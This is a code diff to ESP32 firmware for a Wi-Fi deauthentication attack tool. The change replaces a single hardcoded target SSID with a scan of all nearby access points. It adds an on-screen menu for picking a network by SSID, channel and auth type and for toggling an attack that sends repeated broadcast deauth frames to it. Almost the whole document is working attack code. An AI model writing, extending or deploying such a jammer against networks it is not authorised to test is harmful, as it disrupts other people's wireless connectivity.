@@ -24,10 +24,28 @@ uint8_t deauthFrame[26] = {
 struct Ap {
 	uint8_t bssid[6];
 	uint8_t channel;
+	char ssid[33];
+	wifi_auth_mode_t auth;
 };
 
 Ap aps[24];
-int apCount = 0;
+int apCount			 = 0;
+int apIndex			 = 0;
+bool startAttack = false;
+
+const char* auth_name(wifi_auth_mode_t m) {
+  switch (m) {
+    case WIFI_AUTH_OPEN:            return "OPEN";
+    case WIFI_AUTH_WEP:             return "WEP";
+    case WIFI_AUTH_WPA_PSK:         return "WPA";
+    case WIFI_AUTH_WPA2_PSK:        return "WPA2";
+    case WIFI_AUTH_WPA_WPA2_PSK:    return "WPA/WPA2";
+    case WIFI_AUTH_WPA2_ENTERPRISE: return "WPA2-ENT";
+    case WIFI_AUTH_WPA3_PSK:        return "WPA3";
+    case WIFI_AUTH_WPA2_WPA3_PSK:   return "WPA2/WPA3";
+    default:                        return "OTHER";
+  }
+}
 
 void changeChannel(int ch) {
 	esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
@@ -64,6 +82,8 @@ void sendDeauthFrame(const uint8_t *bssid, const uint8_t *sta, uint8_t ch) {
 
 void begin(Adafruit_SSD1306 &display){
 	apCount = 0;
+	apIndex = 0;
+	startAttack = false;
 	display.clearDisplay();
 	display.setTextSize(1);
 	display.setTextColor(SSD1306_WHITE);
@@ -76,35 +96,45 @@ void begin(Adafruit_SSD1306 &display){
 	delay(100);
 	int n = WiFi.scanNetworks(false, true);
 	for (int i=0; i<n && apCount<24; i++){
-		if (strcmp(WiFi.SSID(i).c_str(), "RN30HY") == 0) {
-			memcpy(aps[apCount].bssid, WiFi.BSSID(i), 6);
-			aps[apCount].channel = WiFi.channel(i);
-			apCount++;
-			display.printf("Target Found\nSSID: %s\nBSSID: %s",
-					WiFi.SSID(i).c_str(), WiFi.BSSIDstr(i).c_str());
-			display.display();
-			break;
-		}
+		memcpy(aps[apCount].bssid, WiFi.BSSID(i), 6);
+		aps[apCount].channel = WiFi.channel(i);
+		strlcpy(aps[apCount].ssid, WiFi.SSID(i).c_str(), sizeof(aps[apCount].ssid));
+		aps[apCount].auth = WiFi.encryptionType(i);
+		apCount++;
 	}
 	WiFi.scanDelete();
 	if (apCount) startWiFiAttack(aps[0].channel);
-	display.clearDisplay();
 }
-void tick(Adafruit_SSD1306 &display){
+void tick(Adafruit_SSD1306 &display, int delta, bool enter){
+	display.clearDisplay();
 	display.setCursor(0, 0);
 	if (!apCount) {
 		display.printf("AP count : 0");
 		display.display();
 		return;
 	}
-	display.printf("Sending D-Frames\n");
+	if (delta != 0)
+		apIndex = ((apIndex + delta) % apCount + apCount) % apCount;
+	if (enter)
+		startAttack = !startAttack;
+	display.printf(
+			"%d/%d\n\n%s\nCH: %02d | %s\n\n%s\n",
+			apIndex + 1, apCount,
+			aps[apIndex].ssid[0] ? aps[apIndex].ssid : "<hidden>",
+			aps[apIndex].channel,
+			auth_name(aps[apIndex].auth),
+			startAttack ? "Attacking" : "...");
 	display.display();
-	for (int a=0; a<apCount; a++) {
-		for (int r=0; r<55; r++)
-			sendDeauthFrame(aps[a].bssid, BROADCAST, aps[a].channel);
-		display.printf("AP: %s CH: %d\n", aps[a].bssid, aps[a].channel);
-		display.display();
+	if (startAttack) {
+		for (int r=0; r<55; r++) 
+			sendDeauthFrame(aps[apIndex].bssid, BROADCAST, aps[apIndex].channel);
 	}
+	// for (int a=0; a<apCount; a++) {
+		// for (int r=0; r<55; r++)
+		// 	sendDeauthFrame(aps[a].bssid, BROADCAST, aps[a].channel);
+		// display.printf("AP: %s CH: %d\n", aps[a].bssid, aps[a].channel);
+		// display.display();
+	// }
 }
 
 void end(){
